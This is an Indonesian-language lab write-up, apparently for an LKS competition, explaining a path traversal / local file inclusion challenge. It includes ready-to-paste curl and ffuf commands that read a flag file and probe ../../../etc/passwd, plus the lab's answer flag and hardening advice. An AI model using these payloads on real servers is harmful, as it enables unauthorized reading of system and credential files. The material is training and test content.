@@ -1,0 +1,80 @@
+========================================================================
+ POC LAB WEB-03 : Path Traversal / Local File Inclusion (LFI)
+ Target         : http://<IP>:8081/view?file=pengumuman.txt
+ Payload Sukses : ../secret_flag.txt
+========================================================================
+
+[1] APA ITU PATH TRAVERSAL?
+------------------------------------------------------------------------
+Path Traversal (sering disebut Directory Traversal) adalah celah
+keamanan web di mana aplikasi mengambil nama file dari input user
+(misal parameter ?file=...) lalu membacanya langsung dari sistem file
+server TANPA memfilter karakter navigasi folder seperti "../".
+
+Di sistem Linux/Windows:
+  .   = folder saat ini
+  ..  = naik 1 tingkat ke folder induk (parent directory)
+
+
+[2] LOGIKA CELAH PADA LAB WEB-03
+------------------------------------------------------------------------
+Di server lab, endpoint /view?file=<nama_file> menggabungkan folder
+"public_docs/" dengan input user.
+  - Input normal : pengumuman.txt
+    Path dibaca  : 01_web_exploitation/public_docs/pengumuman.txt
+
+  - Input exploit: ../secret_flag.txt
+    Path dibaca  : 01_web_exploitation/secret_flag.txt
+    (Karakter "../" membuat server keluar dari folder public_docs/
+     dan membaca file sensitif di folder induknya!)
+
+
+[3] COMMAND SIAP COPAS (CURL & FFUF)
+------------------------------------------------------------------------
+# 1. Eksploitasi langsung pakai curl (dari Kali Linux):
+curl -s "http://192.168.56.1:8081/view?file=../secret_flag.txt" | grep "LKS{"
+
+# 2. Jika dijalankan di host lokal (127.0.0.1):
+curl -s "http://127.0.0.1:8081/view?file=../secret_flag.txt" | grep "LKS{"
+
+# 3. Tips LKS: Cara fuzzing file sensitif dengan ffuf jika belum tahu
+#    berapa tingkat "../" yang dibutuhkan:
+ffuf -u "http://192.168.56.1:8081/view?file=FUZZ" -w <(printf "../secret_flag.txt\n../../secret_flag.txt\n../../../etc/passwd\n") -fr "File tidak ditemukan"
+
+
+[4] PENJELASAN PARAMETER COMMAND
+------------------------------------------------------------------------
+curl -s "URL"
+   -> -s (silent) menyembunyikan progress bar curl agar output bersih.
+
+| grep "LKS{"
+   -> Menyaring output HTML agar hanya baris yang berisi flag saja
+      yang ditampilkan di terminal.
+
+printf "...\n..."
+   -> Membuat wordlist mini on-the-fly berisi beberapa variasi "../"
+      untuk menguji kedalaman folder server (sangat berguna di LKS saat
+      menyerang server Linux sungguhan untuk membaca /etc/passwd atau
+      file config).
+
+
+[5] LANGKAH SOLVE STEP-BY-STEP
+------------------------------------------------------------------------
+1. Buka http://<IP>:8081/view?file=pengumuman.txt di browser.
+2. Di dalam isi pengumuman terdapat petunjuk bahwa secret_flag.txt
+   dipindahkan ke folder induk.
+3. Ubah parameter URL menjadi:
+   http://<IP>:8081/view?file=../secret_flag.txt
+4. Server menampilkan isi file secret_flag.txt beserta flag:
+   LKS{path_traversal_baca_file_server}
+5. Submit flag di dashboard (http://127.0.0.1:8000) atau check_flag.py.
+
+
+[6] CATATAN PENCEGAHAN (UNTUK SESI HARDENING / WAWANCARA LKS)
+------------------------------------------------------------------------
+Agar aman dari Path Traversal, developer harus:
+  - Memakai os.path.basename() untuk membuang semua path "../", ATAU
+  - Memvalidasi apakah os.path.abspath(target) masih diawali oleh
+    folder yang diizinkan (DOCS_DIR), bukan folder induknya, ATAU
+  - Menggunakan whitelist nama file yang boleh diakses.
+========================================================================
